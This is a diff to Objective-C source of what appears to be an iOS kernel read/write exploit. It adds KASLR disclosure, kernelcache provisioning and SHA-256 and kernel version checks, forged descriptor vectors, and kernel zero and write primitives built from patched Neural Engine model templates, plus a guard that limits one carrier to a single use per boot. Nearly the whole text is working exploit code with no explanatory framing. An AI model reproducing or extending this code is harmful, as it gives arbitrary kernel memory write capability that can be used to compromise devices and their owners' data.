@@ -21,6 +21,7 @@
 #import <stdlib.h>
 #import <string.h>
 #import <unistd.h>
+#import <zlib.h>
 
 static NSString *const KRWErrorDomain = @"com.0xjohnny.krw";
 
@@ -54,10 +55,13 @@ static const uint64_t kExactStateOffset = 0x700ULL;
 static const NSUInteger kExactStateCount = 9;
 static const NSUInteger kExactStateRecordCount = kExactStateCount;
 static const uint64_t kExactStateStride = 0x10ULL;
-// The exact carrier exposes one forged output descriptor.  Retain two pointer
-// slots because the read carrier temporarily borrows +0x2748/+0x2750; repair
-// both before the next exact write, while the output parser consumes slot zero.
-static const uint64_t kExactDescriptorVectorOffset = 0x2748ULL;
+// Existing H11/H12/H18 profiles were validated with the exact carrier's
+// descriptor vector overlaid on the read caller's link pair (+0x2748/+0x2750);
+// read setup marks it for repair before the next exact write.  Keep that
+// layout as the default so already-validated profiles are byte-for-byte
+// unchanged.  Profiles validated with a separate vector (vPhone) pin their
+// offset in KRWTargetProfile.exactDescriptorVectorOffset.
+static const uint64_t kDefaultExactDescriptorVectorOffset = 0x2748ULL;
 static const NSUInteger kExactBindVectorCapacity = 2;
 // H16/H11/H18 parser paths have a second, independent bind-validation vector
 // at procedure +0x160. Its type-10 sentinel must not reuse the exact output
@@ -89,6 +93,7 @@ static const uint64_t kKernelDataProofSpan = 0x40ULL;
 static const uint64_t kKernelPageSize = 0x4000ULL;
 static const NSUInteger kHostVMInfo64PrimeCalls = 16;
 static volatile int gKRWZeroRelayKeepalive;
+static const NSUInteger kReadCarrierAttemptLimit = 12;
 static const NSUInteger kBulkReadWindowLimit = 262144;
 static const NSUInteger kBulkReadPollLimit = 524288;
 static const uint64_t kBulkReadSessionLimitMilliseconds =
@@ -242,6 +247,33 @@ static BOOL UsesComposedExactWrite(const KRWTargetProfile *profile) {
         (profile->capabilities & KRWCapabilityTransientZeroWrite) != 0;
 }
 
+static BOOL UsesExactZeroCarrier(const KRWTargetProfile *profile) {
+    return profile &&
+        (profile->exactCarrierFeatures &
+            KRWExactCarrierFeatureZeroViaExact) != 0;
+}
+
+static BOOL UsesHeapExactLogVector(const KRWTargetProfile *profile) {
+    return profile &&
+        (profile->exactCarrierFeatures &
+            KRWExactCarrierFeatureHeapLogVector) != 0;
+}
+
+static uint64_t ExactDescriptorVectorOffset(const KRWTargetProfile *profile) {
+    return (profile && profile->exactDescriptorVectorOffset != 0) ?
+        profile->exactDescriptorVectorOffset :
+        kDefaultExactDescriptorVectorOffset;
+}
+
+static BOOL ExactDescriptorVectorOverlapsReadLinks(
+    const KRWTargetProfile *profile) {
+    const uint64_t offset = ExactDescriptorVectorOffset(profile);
+    const uint64_t end = offset +
+        kExactBindVectorCapacity * sizeof(uint64_t);
+    return offset < kReadEnvelopeOffset + sizeof(uint64_t) &&
+        end > kReadAuxLinkOffset;
+}
+
 static NSString *ComposedExactWriteRoute(const KRWTargetProfile *profile) {
     return profile && profile->zeroMapCount == 2 ?
         @"h18_zero_max" : @"h12_zero_max";
@@ -347,10 +379,83 @@ static BOOL DurableWriteData(NSURL *url, NSData *data) {
     return ok;
 }
 
+static BOOL DecompressGzipFile(NSString *source,
+                               NSString *destination,
+                               NSString **failure) {
+    gzFile input = gzopen(source.fileSystemRepresentation, "rb");
+    if (!input) {
+        if (failure) *failure = @"cannot open gzip kernelcache";
+        return NO;
+    }
+    int fd = open(destination.fileSystemRepresentation,
+                  O_WRONLY | O_CREAT | O_TRUNC, 0600);
+    if (fd < 0) {
+        gzclose(input);
+        if (failure) *failure = [NSString stringWithFormat:
+            @"cannot create decompressed kernelcache: %s", strerror(errno)];
+        return NO;
+    }
+    uint8_t buffer[65536];
+    int count = 0;
+    BOOL ok = YES;
+    while ((count = gzread(input, buffer, sizeof(buffer))) > 0) {
+        const uint8_t *cursor = buffer;
+        size_t remaining = (size_t)count;
+        while (remaining) {
+            ssize_t written = write(fd, cursor, remaining);
+            if (written < 0 && errno == EINTR) continue;
+            if (written <= 0) {
+                ok = NO;
+                break;
+            }
+            cursor += written;
+            remaining -= (size_t)written;
+        }
+        if (!ok) break;
+    }
+    if (count < 0) ok = NO;
+    if (!ok && failure) {
+        int gzError = 0;
+        const char *message = gzerror(input, &gzError);
+        *failure = [NSString stringWithFormat:@"gzip kernelcache read failed: %s",
+            message ? message : "unknown error"];
+    }
+    gzclose(input);
+    if (ok) ok = DurableSyncFD(fd);
+    close(fd);
+    if (!ok) unlink(destination.fileSystemRepresentation);
+    return ok;
+}
+
 static NSString *SHA256(NSData *data) {
     if (!data || data.length > UINT32_MAX) return @"";
     unsigned char digest[CC_SHA256_DIGEST_LENGTH];
     CC_SHA256(data.bytes, (CC_LONG)data.length, digest);
+    NSMutableString *hex = [NSMutableString stringWithCapacity:64];
+    for (NSUInteger i = 0; i < sizeof(digest); ++i) {
+        [hex appendFormat:@"%02x", digest[i]];
+    }
+    return hex;
+}
+
+static NSString *SHA256File(NSString *path) {
+    int fd = path.length ? open(path.fileSystemRepresentation, O_RDONLY) : -1;
+    if (fd < 0) return @"";
+    CC_SHA256_CTX context;
+    CC_SHA256_Init(&context);
+    uint8_t buffer[65536];
+    ssize_t count = 0;
+    while ((count = read(fd, buffer, sizeof(buffer))) > 0) {
+        CC_SHA256_Update(&context, buffer, (CC_LONG)count);
+    }
+    int savedErrno = errno;
+    close(fd);
+    if (count < 0) {
+        errno = savedErrno;
+        return @"";
+    }
+    unsigned char digest[CC_SHA256_DIGEST_LENGTH];
+    CC_SHA256_Final(digest, &context);
     NSMutableString *hex = [NSMutableString stringWithCapacity:64];
     for (NSUInteger i = 0; i < sizeof(digest); ++i) {
         [hex appendFormat:@"%02x", digest[i]];
@@ -367,6 +472,17 @@ static NSString *SysctlString(const char *name) {
     while (size && bytes[size - 1] == 0) --size;
     return [[NSString alloc] initWithBytes:bytes length:size
                                   encoding:NSUTF8StringEncoding];
+}
+
+static BOOL HostnameReadoutCopy(char *buffer, size_t capacity,
+                                size_t *lengthOut) {
+    if (!buffer || capacity < 2) return NO;
+    size_t length = capacity;
+    if (sysctlbyname("kern.hostname", buffer, &length, NULL, 0) != 0 ||
+        length == 0) return NO;
+    size_t used = strnlen(buffer, MIN(length, capacity));
+    if (lengthOut) *lengthOut = used;
+    return YES;
 }
 
 static NSData *HostVMInfo64Copy(NSUInteger calls,
@@ -782,6 +898,7 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
     const KRWTargetProfile *_profile;
     BOOL _exactScratchReady;
     BOOL _exactDescriptorVectorNeedsRepair;
+    BOOL _freshScratchClaimed;
     BOOL _exactScratchChunkIncomplete;
     NSUInteger _exactScratchFieldLimit;
     NSUInteger _exactScratchNextIndex;
@@ -790,6 +907,12 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
     BOOL _zeroRedirectScratchReady;
     BOOL _readContextReady;
     uint64_t _readContextEnvelope;
+    NSData *_hostnameReadoutOriginal;
+    BOOL _hostnameReadoutDirty;
+    uint64_t _hostnameOriginalHigh32;
+    BOOL _hostnameOriginalHigh32Valid;
+    uint64_t _exactZeroBegin;
+    BOOL _exactZeroArmed;
     BOOL _bootstrapRestoreOnly;
     BOOL _allowCompletedExactLoad;
     BOOL _readPrimeOnly;
@@ -893,6 +1016,13 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
 - (BOOL)zero64AtAddress:(uint64_t)address
              loadResult:(KRWModelLoadResult * _Nullable * _Nullable)loadResult
                   error:(NSError **)error;
+- (BOOL)legacyZero64AtAddress:(uint64_t)address
+                   loadResult:(KRWModelLoadResult * _Nullable * _Nullable)loadResult
+                        error:(NSError **)error;
+- (BOOL)zero64ExactAtAddress:(uint64_t)address error:(NSError **)error;
+- (BOOL)loadExactCarrierModelForAddress:(uint64_t)address
+                        literalOneProbe:(BOOL)literalOneProbe
+                                 error:(NSError **)error;
 - (BOOL)bootstrapWrite64AtAddress:(uint64_t)address
                             value:(uint64_t)value
                             error:(NSError **)error;
@@ -908,6 +1038,7 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
 - (BOOL)bootstrapRead64AtAddress:(uint64_t)address
                             value:(uint64_t *)value
                             error:(NSError **)error;
+- (BOOL)claimFreshScratchForCurrentBootWithError:(NSError **)error;
 - (BOOL)prepareExactWriteScratchFromIndex:(NSUInteger)startIndex
                                     error:(NSError **)error;
 - (BOOL)write64ExactAtAddress:(uint64_t)address
@@ -1011,6 +1142,50 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     return UsesH12NativeReadCarrier(_profile);
 }
 
+- (BOOL)claimFreshScratchForCurrentBootWithError:(NSError **)error {
+    if (!UsesExactZeroCarrier(_profile) || _freshScratchClaimed) return YES;
+    NSDictionary<NSString *, id> *binding = CurrentBootBinding();
+    if (!binding[@"boot_session"] && !binding[@"boot_time_sec"]) {
+        return [self fail:
+            @"fresh-scratch guard unavailable: boot binding missing"
+                     code:95 error:error];
+    }
+    NSURL *documents = [[[NSFileManager defaultManager]
+        URLsForDirectory:NSDocumentDirectory inDomains:NSUserDomainMask]
+        firstObject];
+    NSURL *markerURL = [documents
+        URLByAppendingPathComponent:@"krw-fresh-scratch.plist"];
+    NSDictionary *marker =
+        [NSDictionary dictionaryWithContentsOfURL:markerURL];
+    if ([marker isKindOfClass:NSDictionary.class] &&
+        [marker[@"schema"] unsignedIntValue] == 1 &&
+        [marker[@"profile"] isEqualToString:KRWTargetProfileName(_profile)] &&
+        BootBindingMatches(marker, binding)) {
+        return [self fail:[NSString stringWithFormat:
+            @"fresh-scratch guard: exact-zero scratch was already consumed on this boot (profile=%@ marker=%@); reboot the guest before retrying",
+            KRWTargetProfileName(_profile), markerURL.path]
+                     code:95 error:error];
+    }
+    NSMutableDictionary<NSString *, id> *next = [binding mutableCopy];
+    next[@"schema"] = @1;
+    next[@"profile"] = KRWTargetProfileName(_profile);
+    NSError *plistError = nil;
+    NSData *plist = [NSPropertyListSerialization
+        dataWithPropertyList:next format:NSPropertyListXMLFormat_v1_0
+                     options:0 error:&plistError];
+    if (!plist || !DurableWriteData(markerURL, plist)) {
+        return [self fail:[NSString stringWithFormat:
+            @"fresh-scratch guard marker write failed: %@",
+            plistError.localizedDescription ?: markerURL.path]
+                     code:95 error:error];
+    }
+    _freshScratchClaimed = YES;
+    [self emit:[NSString stringWithFormat:
+        @"FRESH_SCRATCH GUARD PASS boot=%@ marker=%@",
+        binding[@"boot_session"] ?: @"clock-only", markerURL.path]];
+    return YES;
+}
+
 - (NSURL *)reportURL {
     NSURL *documents = [[[NSFileManager defaultManager]
         URLsForDirectory:NSDocumentDirectory inDomains:NSUserDomainMask]
@@ -1047,8 +1222,45 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         @"kernelcache",
     ];
     for (NSString *name in names) {
+        // Optional offline bundle resource.  Raw Mach-O fileset resources can
+        // be re-signed by the installer, so gzipped resources are also
+        // accepted; the decompressed payload is checked against the profile
+        // SHA-256 seal when one is configured.  Proprietary kernelcaches are
+        // never required to live in the repository.
+        NSURL *compressed = [NSBundle.mainBundle URLForResource:name
+                                                  withExtension:@"gz"];
+        if (compressed) return compressed.path;
         NSString *path = [NSBundle.mainBundle pathForResource:name ofType:nil];
         if (path.length) return path;
+    }
+    return nil;
+}
+
+- (NSString *)provisionedKernelcachePath {
+    // Out-of-band provisioning for exact-build profiles whose kernelcache is
+    // not distributed with the app.  The app has UIFileSharingEnabled, so a
+    // raw or gzipped image can be placed in Documents; Library/Caches/
+    // Kernelcaches is also accepted.  The profile SHA-256 seal is verified
+    // after any gzip decompression before the resolver sees the image.
+    NSString *profile = KRWTargetProfileName(_profile);
+    NSArray<NSString *> *names = @[
+        [NSString stringWithFormat:@"kernelcache.%@", profile],
+        [NSString stringWithFormat:@"kernelcache.%@.gz", profile],
+        @"kernelcache",
+        @"kernelcache.gz",
+    ];
+    NSURL *documents = self.reportURL.URLByDeletingLastPathComponent;
+    NSURL *cacheDirectory =
+        self.kernelcacheCacheURL.URLByDeletingLastPathComponent;
+    for (NSURL *directory in @[documents, cacheDirectory]) {
+        for (NSString *name in names) {
+            NSString *path =
+                [directory URLByAppendingPathComponent:name].path;
+            if ([[NSFileManager defaultManager]
+                    fileExistsAtPath:path]) {
+                return path;
+            }
+        }
     }
     return nil;
 }
@@ -1333,6 +1545,28 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     }
     [self emit:[NSString stringWithFormat:@"TARGET %@",
         KRWTargetProfileName(_profile)]];
+    if (_profile->requiredKernelVersionSubstring) {
+        NSString *version = SysctlString("kern.version");
+        const char *versionUTF8 = version.UTF8String;
+        if (!versionUTF8 || !strstr(versionUTF8,
+                _profile->requiredKernelVersionSubstring)) {
+            return [self fail:[NSString stringWithFormat:
+                @"runtime kernel version seal mismatch: %@",
+                version.length ? version : @"unavailable"]
+                             code:11 error:error];
+        }
+        NSString *uuid = SysctlString("kern.uuid");
+        if (_profile->requiredKernelUUID && uuid.length &&
+            [uuid caseInsensitiveCompare:@(_profile->requiredKernelUUID)] !=
+                NSOrderedSame) {
+            return [self fail:[NSString stringWithFormat:
+                @"runtime kernel UUID seal mismatch: %@", uuid]
+                             code:11 error:error];
+        }
+        [self emit:[NSString stringWithFormat:
+            @"RUNTIME SEAL version=%@ uuid=%@",
+            version, uuid.length ? uuid : @"unavailable"]];
+    }
     if (![self loadTemplates:error]) return NO;
 
     NSDictionary<NSString *, id> *binding = CurrentBootBinding();
@@ -1398,35 +1632,100 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             timeoutSeconds = (unsigned)MIN(parsedTimeout, 600ULL);
         }
 
-        NSString *kernelcachePath = self.bundledKernelcachePath;
-        BOOL bundled = kernelcachePath.length != 0;
-        NSURL *cacheURL = self.kernelcacheCacheURL;
-        BOOL preexistingCache = !bundled &&
-            [NSFileManager.defaultManager fileExistsAtPath:cacheURL.path];
-        if (bundled) {
-            [self emit:[NSString stringWithFormat:
-                @"KASLR KERNELCACHE using bundled exact-build image path=%@",
-                kernelcachePath]];
+        NSString *explicitKernelcachePath =
+            ArgumentValue(arguments, @"--kernelcache-path=");
+        if (!explicitKernelcachePath.length) {
+            explicitKernelcachePath = NSProcessInfo.processInfo.environment[
+                @"KRW_KERNELCACHE_PATH"];
         }
+        NSString *kernelcachePath = nil;
+        BOOL fromBundle = NO;
+        BOOL provisioned = NO;
+        if (explicitKernelcachePath.length) {
+            if (![[NSFileManager defaultManager]
+                    fileExistsAtPath:explicitKernelcachePath]) {
+                return [self fail:[NSString stringWithFormat:
+                    @"explicit kernelcache path not found: %@",
+                    explicitKernelcachePath] code:12 error:error];
+            }
+            kernelcachePath = explicitKernelcachePath;
+            provisioned = YES;
+            [self emit:[NSString stringWithFormat:
+                @"KASLR KERNELCACHE using explicit path=%@",
+                kernelcachePath]];
+        } else {
+            kernelcachePath = self.bundledKernelcachePath;
+            fromBundle = kernelcachePath.length != 0;
+            if (fromBundle) {
+                [self emit:[NSString stringWithFormat:
+                    @"KASLR KERNELCACHE using bundled exact-build image path=%@",
+                    kernelcachePath]];
+            }
+        }
+        if (!kernelcachePath.length) {
+            kernelcachePath = self.provisionedKernelcachePath;
+            provisioned = kernelcachePath.length != 0;
+            if (provisioned) {
+                [self emit:[NSString stringWithFormat:
+                    @"KASLR KERNELCACHE using provisioned exact-build image path=%@",
+                    kernelcachePath]];
+            }
+        }
+        NSURL *cacheURL = self.kernelcacheCacheURL;
+        BOOL preexistingCache = kernelcachePath.length == 0 &&
+            [NSFileManager.defaultManager fileExistsAtPath:cacheURL.path];
 
         KSLideStatus status = KSLideStatusError;
         KSLideResult result = {0};
         NSString *writableDirectory =
             self.reportURL.URLByDeletingLastPathComponent.path;
         for (NSUInteger attempt = 0; attempt < 2; ++attempt) {
-            if (!bundled) {
-                if (![NSFileManager.defaultManager
-                        fileExistsAtPath:cacheURL.path] &&
+            if (!kernelcachePath.length) {
+                if (!preexistingCache &&
                     ![self downloadKernelcacheToURL:cacheURL
                                             machine:machine build:build]) {
-                    return [self fail:
-                        @"could not download the exact-build kernelcache"
-                                     code:12 error:error];
+                    NSString *guidance = _profile->kernelcacheSHA256 ?
+                        [NSString stringWithFormat:
+                            @" Place the sealed exact kernelcache at Documents/kernelcache.%s (or .gz) or Library/Caches/Kernelcaches/kernelcache.%s.im4p; see readme.md.",
+                            _profile->identifier, _profile->identifier] :
+                        @"";
+                    return [self fail:[NSString stringWithFormat:
+                        @"could not obtain the exact-build kernelcache for %@/%@.%@",
+                        machine, build, guidance] code:12 error:error];
                 }
                 kernelcachePath = cacheURL.path;
                 [self emit:[NSString stringWithFormat:
                     @"KASLR KERNELCACHE cache %@ path=%@",
                     preexistingCache ? @"HIT" : @"READY", kernelcachePath]];
+            }
+            if ([kernelcachePath.pathExtension caseInsensitiveCompare:@"gz"] ==
+                NSOrderedSame) {
+                NSString *decompressionFailure = nil;
+                if (!DecompressGzipFile(kernelcachePath, cacheURL.path,
+                                        &decompressionFailure)) {
+                    return [self fail:[NSString stringWithFormat:
+                        @"KASLR kernelcache decompression failed: %@",
+                        decompressionFailure ?: @"unknown error"]
+                                     code:12 error:error];
+                }
+                kernelcachePath = cacheURL.path;
+                [self emit:[NSString stringWithFormat:
+                    @"KASLR KERNELCACHE decompressed path=%@",
+                    kernelcachePath]];
+            }
+            if (_profile->kernelcacheSHA256) {
+                NSString *actualSHA = SHA256File(kernelcachePath);
+                if (![actualSHA isEqualToString:
+                        @(_profile->kernelcacheSHA256)]) {
+                    return [self fail:[NSString stringWithFormat:
+                        @"KASLR kernelcache SHA-256 mismatch expected=%s actual=%@ path=%@",
+                        _profile->kernelcacheSHA256,
+                        actualSHA.length ? actualSHA : @"unreadable",
+                        kernelcachePath]
+                                     code:12 error:error];
+                }
+                [self emit:[NSString stringWithFormat:
+                    @"KASLR KERNELCACHE SHA-256 PASS %@", actualSHA]];
             }
 
             [self emit:[NSString stringWithFormat:
@@ -1441,13 +1740,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 @"KASLR DISCLOSURE result=%d total_ms=%llu reason=%s",
                 status, ElapsedMilliseconds(_kaslrStartTicks),
                 kslide_last_reason()]];
-            if (status != KSLideStatusKernelcacheUnavailable || bundled ||
-                !preexistingCache || attempt != 0) {
+            if (status != KSLideStatusKernelcacheUnavailable || fromBundle ||
+                provisioned || !preexistingCache || attempt != 0) {
                 break;
             }
             [self emit:@"KASLR KERNELCACHE cached image rejected; downloading a fresh copy"];
             [NSFileManager.defaultManager removeItemAtURL:cacheURL error:nil];
             preexistingCache = NO;
+            kernelcachePath = nil;
         }
 
         if (status != KSLideStatusPass) {
@@ -1506,6 +1806,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                          code:15 error:error];
     }
 
+    _transport.patchANEDeviceInfoIsVirtualMachine =
+        _profile->patchANEDeviceInfoIsVirtualMachine != 0;
     NSError *transportError = nil;
     if (![_transport startWithError:&transportError]) {
         return [self fail:transportError.localizedDescription
@@ -2121,11 +2423,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _exactScratchReady = NO;
         _exactDescriptorVectorNeedsRepair = NO;
         [self emit:@"EXACT_SCRATCH SKIP route=profile-read-only"];
-    } else if (usesComposedExact && !isH12) {
+    } else if (usesComposedExact && !isH12 &&
+               !UsesExactZeroCarrier(_profile)) {
         // H18 uses its device-validated zero carrier plus the proven max
         // carrier. H12 also keeps that route for nonzero values, but prepares
         // the bounded direct graph below so requested zeroes have an exact
         // final store rather than the native zero graph's parser residue.
+        // Builds whose native zero carrier cannot redirect its zero store use
+        // the exact-write graph for zeroes and therefore still build it here.
         _exactScratchReady = YES;
         _exactDescriptorVectorNeedsRepair = NO;
         [self emit:[NSString stringWithFormat:
@@ -2384,6 +2689,17 @@ static void KSLideLogToContext(void *opaque, const char *message) {
              loadResult:(KRWModelLoadResult * _Nullable * _Nullable)loadResult
                   error:(NSError **)error {
     if (loadResult) *loadResult = nil;
+    if (UsesExactZeroCarrier(_profile) && _exactScratchReady) {
+        return [self zero64ExactAtAddress:address error:error];
+    }
+    return [self legacyZero64AtAddress:address loadResult:loadResult
+                                 error:error];
+}
+
+- (BOOL)legacyZero64AtAddress:(uint64_t)address
+                   loadResult:(KRWModelLoadResult * _Nullable * _Nullable)loadResult
+                        error:(NSError **)error {
+    if (loadResult) *loadResult = nil;
     if (![self validateAlignedWriteAddress:address error:error]) return NO;
     if (_profile->zeroMapCount == 2 &&
         ![self prepareZeroRedirectScratchWithError:error]) return NO;
@@ -2608,6 +2924,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                     error:(NSError **)error {
     _exactScratchReady = NO;
     _exactDescriptorVectorNeedsRepair = YES;
+    if (UsesExactZeroCarrier(_profile) &&
+        ![self claimFreshScratchForCurrentBootWithError:error]) {
+        return NO;
+    }
     // The exact-write descriptor vector overlaps the read graph's aux and
     // envelope slots. Rebuild the read graph if this path is used later.
     _readContextReady = NO;
@@ -2615,6 +2935,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     uint64_t scratchEnd = 0;
     uint64_t exactEnd = 0;
     uint64_t traceCounter = 0;
+    const uint64_t descriptorVectorOffset =
+        ExactDescriptorVectorOffset(_profile);
     uint64_t descriptorVectorStart = 0;
     uint64_t descriptorVectorEnd = 0;
     uint64_t bindSentinelVectorStart = 0;
@@ -2627,7 +2949,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         __builtin_add_overflow(self.scratchAddress, kExactScratchEndOffset,
                                &exactEnd) ||
         __builtin_add_overflow(self.scratchAddress,
-                               kExactDescriptorVectorOffset,
+                               descriptorVectorOffset,
                                &descriptorVectorStart) ||
         __builtin_add_overflow(descriptorVectorStart,
                                kExactBindVectorCapacity * sizeof(uint64_t),
@@ -2760,10 +3082,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     EXACT_SCRATCH_WRITE(triples + 0x10, 0);
     // d395a8 treats +0x08/+0x10/+0x18 as begin/current/end.  Point begin at
     // the post-record cursor: after the single observed append, current equals
-    // begin and d39d10 takes its empty-vector fast path.
-    EXACT_SCRATCH_WRITE(logVector + 0x08, logBufferEnd);
-    // The final exact-write control initializes current (+0x10) to logBuffer.
-    EXACT_SCRATCH_WRITE(logVector + 0x18, logBufferEnd);
+    // begin and d39d10 takes its empty-vector fast path.  Builds that perform
+    // repeated exact loads leave the vector empty so the first append grows a
+    // real heap buffer instead of trying to free scratch storage.
+    if (!UsesHeapExactLogVector(_profile)) {
+        EXACT_SCRATCH_WRITE(logVector + 0x08, logBufferEnd);
+        // The final exact-write control initializes current (+0x10) to logBuffer.
+        EXACT_SCRATCH_WRITE(logVector + 0x18, logBufferEnd);
+    }
     // The vector is followed by an unordered-map header.  These fields must
     // not inherit scratch contents even though the empty fast path skips use.
     EXACT_SCRATCH_WRITE(logVector + 0x20, 0);
@@ -2812,8 +3138,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                           kExactStateRecordCount * kExactStateStride <=
                       kScratchChildAOffset,
               @"exact state vector/cache packing is outside protected gaps");
-    NSCAssert(kExactDescriptorVectorOffset >= kScratchAuxOffset + 0xb0 &&
-                  kExactDescriptorVectorOffset +
+    NSCAssert(descriptorVectorOffset >= kScratchAuxOffset + 0xb0 &&
+                  descriptorVectorOffset +
                           kExactBindVectorCapacity * sizeof(uint64_t) <=
                       kExactFakeProcedureOffset &&
                   kExactBindSentinelMetadataOffset + 0x58 <=
@@ -2836,13 +3162,18 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                   kExactBindSentinelMetadataOffset + 0x58 <=
                       kExactFakeProcedureOffset,
               @"exact descriptor/graph packing is outside protected scratch");
-    NSCAssert(kReadAuxLinkOffset == kExactDescriptorVectorOffset &&
-                  kReadEnvelopeOffset ==
-                      kExactDescriptorVectorOffset + sizeof(uint64_t) &&
-                  kReadEnvelopeOffset + sizeof(uint64_t) ==
-                      kExactDescriptorVectorOffset +
-                          kExactBindVectorCapacity * sizeof(uint64_t),
-              @"read repair slots are outside the exact descriptor vector");
+    NSCAssert((descriptorVectorOffset == kReadAuxLinkOffset &&
+               kReadEnvelopeOffset ==
+                   descriptorVectorOffset + sizeof(uint64_t) &&
+               kReadEnvelopeOffset + sizeof(uint64_t) ==
+                   descriptorVectorOffset +
+                       kExactBindVectorCapacity * sizeof(uint64_t)) ||
+                  (descriptorVectorOffset >=
+                       kReadEnvelopeOffset + sizeof(uint64_t) &&
+                   descriptorVectorOffset +
+                           kExactBindVectorCapacity * sizeof(uint64_t) <=
+                       kKernelDataProofOffset),
+              @"exact descriptor vector overlaps read links or proof window");
     if (startIndex > count) {
         return [self fail:[NSString stringWithFormat:
             @"exact scratch resume index %lu exceeds %lu fields",
@@ -2856,7 +3187,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // Keep trace traffic bounded even when scratch is now outside the ring.
     // H12's linker-padding scratch does not overlap that trace and its native
     // zero graph is transient, so do not touch the unrelated counter here.
-    if (!h12NaturalZero &&
+    if (!h12NaturalZero && !UsesExactZeroCarrier(_profile) &&
         ![self zero64AtAddress:traceCounter error:error]) return NO;
     [self emit:[NSString stringWithFormat:
         @"EXACT_SCRATCH TRACE_RESET counter=%@ start=%lu skipped=%d",
@@ -2875,7 +3206,16 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // from loader zero; pointer-sized and larger fields remain safe under
         // the normal zero+max composition.
         BOOL fieldWritten = YES;
-        if (!h12NaturalZero || writes[i].value != 0) {
+        if (UsesExactZeroCarrier(_profile)) {
+            // Fresh-boot scratch is zero-filled. Seed nonzero fields directly
+            // with the max carrier so the exact-zero carrier is not invoked
+            // before its scratch graph exists, and skip zero fields entirely.
+            if (writes[i].value != 0) {
+                fieldWritten = [self write64MaxAtAddress:writes[i].address
+                                                   value:writes[i].value
+                                                   error:error];
+            }
+        } else if (!h12NaturalZero || writes[i].value != 0) {
             BOOL smallH12Scalar = h12NaturalZero &&
                 (writes[i].value == 1 || writes[i].value == 10);
             fieldWritten = smallH12Scalar ?
@@ -2926,10 +3266,155 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     }
     _exactScratchReady = YES;
     _exactDescriptorVectorNeedsRepair = NO;
+    _exactZeroBegin = 0;
+    _exactZeroArmed = NO;
     [self emit:[NSString stringWithFormat:
         @"EXACT_SCRATCH READY context=%@ procedure=%@ writes=%lu end=%@ elapsed_ms=%llu",
         Hex64(context), Hex64(procedure), (unsigned long)count,
         Hex64(exactEnd), ElapsedMilliseconds(scratchStart)]];
+    return YES;
+}
+
+- (BOOL)loadExactCarrierModelForAddress:(uint64_t)address
+                        literalOneProbe:(BOOL)literalOneProbe
+                                   tag:(NSString *)tag
+                          h18Completed:(BOOL *)h18CompletedOut
+                                 error:(NSError **)error {
+    if (_exactWriteTemplate.length != 81920 ||
+        Read64(_exactWriteTemplate, 0xd8) != 0x33c0 ||
+        Read32(_exactWriteTemplate, 0xec) != 406 ||
+        Read32(_exactWriteTemplate, 0xbcc) != 126 ||
+        Read32(_exactWriteTemplate, 0xbd0) != 0x3000 ||
+        Read32(_exactWriteTemplate, 0x6600) != 97 ||
+        Read32(_exactWriteTemplate, 0x6734) != 98 ||
+        Read32(_exactWriteTemplate, 0x6d38) != 103 ||
+        Read32(_exactWriteTemplate, 0x6e6c) != 104 ||
+        Read32(_exactWriteTemplate, 0x6fa0) != 165 ||
+        Read32(_exactWriteTemplate, 0x70d4) != 166 ||
+        Read32(_exactWriteTemplate, 0x6638) != 0 ||
+        Read32(_exactWriteTemplate, 0x676c) != 0 ||
+        Read32(_exactWriteTemplate, 0x6d70) != 0 ||
+        Read32(_exactWriteTemplate, 0x6ea4) != 0 ||
+        Read32(_exactWriteTemplate, 0x6fd8) != 0 ||
+        Read32(_exactWriteTemplate, 0x710c) != 0 ||
+        Read32(_exactWriteTemplate, 0x71dc) != 0x675 ||
+        Read32(_exactWriteTemplate, 0x71e0) != 0 ||
+        Read32(_exactWriteTemplate, 0x71e4) != 0x676 ||
+        Read32(_exactWriteTemplate, 0x71e8) != 0 ||
+        Read64(_exactWriteTemplate, 0x5158) != 0xf8) {
+        _exactScratchReady = NO;
+        return [self fail:@"write64_exact template scalar mismatch"
+                         code:29 error:error];
+    }
+    const uint64_t base = self.scratchAddress;
+    const uint64_t context = base + kExactFakeContextOffset;
+    const uint64_t procedure = base + kExactFakeProcedureOffset;
+    const BOOL h18ExactLayout = _profile->zeroMapCount == 2;
+    const uint32_t callerProcedureLowPlane =
+        _profile->exactCallerProcedureLowPlane ?
+            _profile->exactCallerProcedureLowPlane :
+            (h18ExactLayout ? 163 : 165);
+    const uint32_t callerProcedureHighPlane = callerProcedureLowPlane + 1;
+    NSMutableData *model = [_exactWriteTemplate mutableCopy];
+    BOOL patched = model &&
+        Write32(model, 0x6638, (uint32_t)context) &&
+        Write32(model, 0x676c, (uint32_t)(context >> 32)) &&
+        Write32(model, 0x6d70, (uint32_t)procedure) &&
+        Write32(model, 0x6ea4, (uint32_t)(procedure >> 32)) &&
+        Write32(model, 0x6fd8, (uint32_t)procedure) &&
+        Write32(model, 0x710c, (uint32_t)(procedure >> 32)) &&
+        Write32(model, 0x6fa0, callerProcedureLowPlane) &&
+        Write32(model, 0x70d4, callerProcedureHighPlane) &&
+        (!literalOneProbe || Write32(model, 0x71e0, 1)) &&
+        Write64(model, 0x5158, 0);
+    if (!patched) {
+        _exactScratchReady = NO;
+        return [self fail:@"write64_exact model patch failed"
+                         code:29 error:error];
+    }
+    KRWModelLoadResult *result = [_transport loadModelData:model
+        tag:tag error:error];
+    [self emit:[NSString stringWithFormat:
+        @"write64_exact transport loaded=%d exception=%d handle=%llu inputs=%u outputs=%u error=%@ allow_completed=%d",
+        result.loaded, result.exceptionRaised, result.programHandle,
+        result.numInputs, result.numOutputs,
+        result.errorChain ?: @"missing-result", _allowCompletedExactLoad]];
